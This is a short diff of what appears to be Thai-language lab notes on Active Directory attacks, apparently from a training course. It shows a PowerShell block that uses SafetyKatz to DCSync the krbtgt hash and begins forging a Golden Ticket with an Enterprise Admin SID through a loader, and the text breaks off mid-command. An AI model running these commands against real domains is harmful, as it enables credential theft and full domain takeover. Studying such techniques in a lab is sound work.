@@ -26,7 +26,6 @@
 ```powershell
 # Step 1 - DCSync ดึง krbtgt hash
 SafetyKatz.exe "lsadump::dcsync /user:dcorp\krbtgt" "exit"
-
 # Step 2 - Forge Golden Ticket + ยัด EA SID เข้าไป
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "kerberos::golden 
   /user:Administrator 
